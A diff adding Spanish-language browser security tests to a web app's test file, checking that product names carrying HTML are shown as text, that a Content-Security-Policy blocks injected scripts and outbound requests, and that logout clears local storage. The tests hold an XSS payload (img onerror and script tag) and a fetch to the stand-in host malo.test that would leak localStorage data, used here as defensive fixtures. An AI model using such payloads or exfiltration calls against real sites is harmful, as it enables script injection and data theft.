@@ -259,3 +259,38 @@ test('en el celular nada se sale de ancho', async () => {
   }
   assert.deepEqual(p.errores, []);
 });
+
+test('seguridad: un nombre con HTML se ve como texto y no se ejecuta', async () => {
+  const veneno = '<img src=x onerror="window.hackeado=1"><script>window.hackeado=1</script>';
+  await e.db.query('insert into productos (nombre, descripcion, "categoriaId") values ($1,$2,$3)', [veneno, veneno, a.categoria]);
+  const p = await pagina('duena');
+  await p.getByRole('switch', { name: veneno }).waitFor();
+  await ir(p, 'Productos');
+  await p.getByText('window.hackeado').first().waitFor();
+  assert.equal(await p.evaluate(() => window.hackeado), undefined);
+  await e.db.query('delete from productos where nombre=$1', [veneno]);
+});
+
+test('seguridad: aunque alguien lograra inyectar código, el navegador no lo corre ni lo deja salir', async () => {
+  const p = await pagina('duena');
+  await p.getByRole('navigation').waitFor();
+  // Un sitio ajeno que sí contesta: si algo lo frena, es la página.
+  await p.route('https://malo.test/**', (r) => r.fulfill({ status: 200, headers: { 'access-control-allow-origin': '*' }, body: 'ok' }));
+  const r = await p.evaluate(async () => {
+    const s = document.createElement('script'); s.textContent = 'window.enLinea=1'; document.body.append(s);
+    document.body.insertAdjacentHTML('beforeend', '<img src="data:," onerror="window.atributo=1">');
+    const f = document.createElement('iframe'); f.src = 'https://malo.test'; document.body.append(f);
+    await new Promise((ok) => setTimeout(ok, 200));
+    const fuga = await fetch('https://malo.test/?t=' + localStorage.length).then(() => 'salió', () => 'bloqueado');
+    return { corrio: Boolean(window.enLinea || window.atributo), fuga };
+  });
+  assert.deepEqual(r, { corrio: false, fuga: 'bloqueado' });
+  assert.match(await p.locator('meta[http-equiv="Content-Security-Policy"]').getAttribute('content'), /connect-src 'self' http:\/\/localhost:3000;/);
+});
+
+test('seguridad: al salir no queda nada de la sesión en el dispositivo', async () => {
+  const p = await pagina('duena');
+  await p.getByRole('button', { name: 'Salir' }).click();
+  await p.getByRole('button', { name: 'Entrar' }).waitFor();
+  assert.equal(await p.evaluate(() => localStorage.length), 0);
+});
